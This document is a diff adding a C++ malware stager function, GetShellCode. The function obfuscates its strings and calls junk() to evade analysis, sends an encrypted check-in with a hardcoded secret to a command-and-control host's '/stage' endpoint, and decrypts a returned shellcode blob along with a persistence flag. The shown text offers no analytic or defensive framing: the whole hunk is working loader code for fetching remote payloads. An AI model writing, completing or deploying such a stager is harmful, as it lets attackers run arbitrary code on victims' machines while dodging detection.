@@ -1,0 +1,55 @@
+ShellCodeData GetShellCode(const wchar_t* C2_HOST, const INTERNET_PORT C2_PORT) {
+    ShellCodeData result;
+    result.persistence = false;
+    junk();
+
+    const char* s_action  = AY_OBFUSCATE("action");
+    const char* s_stager  = AY_OBFUSCATE("stager");
+    const char* s_ts      = AY_OBFUSCATE("ts");
+    const char* s_secret  = AY_OBFUSCATE("secret");
+    const char* s_secret_val = AY_OBFUSCATE("my_super_secret_2024");
+    const char* s_key     = AY_OBFUSCATE("key");
+    const char* s_iv      = AY_OBFUSCATE("iv");
+    const char* s_blob    = AY_OBFUSCATE("blob");
+    const char* s_persist = AY_OBFUSCATE("persistence");
+    const wchar_t* s_stage = AY_OBFUSCATE(L"/stage");
+
+    Json j;
+    j[s_action] = s_stager;
+    j[s_ts]     = (long long)time(nullptr);
+    j[s_secret] = s_secret_val;
+
+    MyString json_str = j.dump();
+    MyString encrypted = encode_payload(json_str);
+
+    MyString response = HttpPost(C2_HOST, s_stage, encrypted, C2_PORT, true);
+
+    if (response.empty()) {
+        return result;
+    }
+
+    MyString decrypted = decode_payload(response);
+    if (decrypted.empty()) {
+        return result;
+    }
+
+    Json reply = Json::parse(decrypted);
+
+    MyString action = reply.value(s_action, "");
+    if (action != MyString(s_stager)) {
+        return result;
+    }
+
+    MyString key_b64  = reply.value(s_key,  "");
+    MyString iv_b64   = reply.value(s_iv,   "");
+    MyString blob_b64 = reply.value(s_blob, "");
+
+    if (key_b64.empty() || iv_b64.empty() || blob_b64.empty()) {
+        return result;
+    }
+
+    result.shellcode   = decryptShellCode(key_b64, iv_b64, blob_b64);
+    result.persistence = reply.value(s_persist, false);
+
+    return result;
+}
